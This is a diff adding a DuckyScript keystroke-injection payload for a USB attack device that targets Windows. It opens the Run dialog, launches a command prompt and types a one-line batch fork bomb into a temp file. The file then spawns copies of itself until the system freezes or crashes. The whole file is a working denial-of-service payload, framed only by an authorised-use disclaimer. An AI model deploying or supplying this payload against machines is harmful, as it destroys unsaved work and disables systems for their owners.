@@ -1,0 +1,16 @@
+REM Batch Fork Bomb - Ultra Fast
+REM WARNING: EXTREMELY DESTRUCTIVE! WILL CRASH THE SYSTEM!
+REM Uses batch script for maximum speed
+REM Target: Windows
+REM NOTE: ONLY use on systems you own or have explicit authorization to test
+REM WILL CAUSE SYSTEM FREEZE/CRASH - UNSAVED WORK WILL BE LOST!
+
+DELAY 2000
+GUI r
+DELAY 500
+STRING cmd
+ENTER
+DELAY 700
+REM Create and execute fork bomb batch file
+STRING echo :s > %temp%\b.bat & echo start cmd /c %temp%\b.bat >> %temp%\b.bat & echo goto s >> %temp%\b.bat & %temp%\b.bat
+ENTER
